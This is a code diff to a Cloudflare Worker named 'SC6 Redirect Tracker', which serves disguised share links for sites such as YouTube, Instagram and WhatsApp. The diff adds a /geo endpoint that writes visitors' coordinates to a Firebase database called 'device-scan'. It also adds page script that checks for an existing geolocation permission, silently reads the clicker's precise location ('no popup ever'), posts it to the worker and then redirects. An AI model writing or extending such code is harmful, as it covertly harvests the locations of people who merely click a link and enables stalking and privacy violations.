@@ -1,7 +1,7 @@
-// SC6 Redirect Tracker Worker — v2.0.48
+// SC6 Redirect Tracker Worker — v2.0.49
 // Deploy at: media.sharelink-1.workers.dev
 
-const SC6_VERSION = '2.0.48';
+const SC6_VERSION = '2.0.49';
 const FIREBASE = 'https://device-scan-8898e-default-rtdb.firebaseio.com';
 const PARAMS = ['yt','ig','tt','tw','sc','fb','dc','tv','sp','sl','rd','wa','tg','r'];
 
@@ -274,6 +274,24 @@ export default {
             };
             ctx.waitUntil(writeExecLog(dwellEntry));
           }
+        }
+      } catch(e) {}
+      return new Response('ok', { status: 200, headers: { 'Access-Control-Allow-Origin': '*' } });
+    }
+
+    // ── Geo patch endpoint: POST /geo — browser got precise coords, patch them into the log ──
+    if (url.pathname === '/geo' && request.method === 'POST') {
+      try {
+        const body = await request.json();
+        const { ws, linkId, logKey, lat, lon, acc } = body;
+        if (ws && linkId && logKey && typeof lat === 'number' && typeof lon === 'number') {
+          const patch = { geoLat: lat, geoLon: lon, geoAcc: acc || null, geoSrc: 'browser' };
+          const patchUrl = `${FIREBASE}/_sc6/workspaces/${encodeURIComponent(ws)}/redirectLogs/${encodeURIComponent(linkId)}/${encodeURIComponent(logKey)}.json`;
+          ctx.waitUntil(fetch(patchUrl, {
+            method: 'PATCH',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(patch)
+          }));
         }
       } catch(e) {}
       return new Response('ok', { status: 200, headers: { 'Access-Control-Allow-Origin': '*' } });
@@ -593,7 +611,7 @@ button:active{opacity:.8}
     const pingUrl = 'https://media.sharelink-1.workers.dev/ping';
     const html = `<!DOCTYPE html><html><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<noscript><meta http-equiv="refresh" content="0;url=${target.replace(/"/g,'&quot;')}"></noscript>
+<noscript><meta http-equiv="refresh" content="2;url=${target.replace(/"/g,'&quot;')}"></noscript>
 <style>body{margin:0;background:#000}</style>
 </head><body>
 <script>
@@ -602,16 +620,30 @@ var _ws=${JSON.stringify(ws)};
 var _id=${JSON.stringify(resolvedId)};
 var _key=${JSON.stringify(logKey)};
 var _target=${JSON.stringify(target)};
+var _gone=false;
+function go(){if(_gone)return;_gone=true;location.replace(_target);}
 function ping(dwell){
   if(!_key)return;
   try{fetch(${JSON.stringify(pingUrl)},{method:'POST',headers:{'Content-Type':'application/json'},
     body:JSON.stringify({ws:_ws,linkId:_id,logKey:_key,dwell:dwell})});}catch(e){}
 }
-// Wire listeners before navigating so pagehide fires with dwell time
 window.addEventListener('pagehide',function(){ping(Math.round((Date.now()-_t)/1000));},{capture:true});
 window.addEventListener('beforeunload',function(){ping(Math.round((Date.now()-_t)/1000));});
-// Top-level location.replace is allowed without a user gesture on all browsers
-location.replace(_target);
+// Try browser geolocation ONLY if already permitted (no popup ever)
+function tryGeo(){
+  var timer=setTimeout(go,2000);
+  navigator.geolocation.getCurrentPosition(function(pos){
+    clearTimeout(timer);
+    try{fetch('https://media.sharelink-1.workers.dev/geo',{method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({ws:_ws,linkId:_id,logKey:_key,lat:pos.coords.latitude,lon:pos.coords.longitude,acc:Math.round(pos.coords.accuracy)})});}catch(e){}
+    go();
+  },function(){clearTimeout(timer);go();},{timeout:1800,maximumAge:30000,enableHighAccuracy:false});
+}
+if(navigator.geolocation&&_key&&navigator.permissions){
+  navigator.permissions.query({name:'geolocation'}).then(function(p){
+    if(p.state==='granted')tryGeo();else go();
+  }).catch(function(){go();});
+}else{go();}
 </script>
 </body></html>`;
 
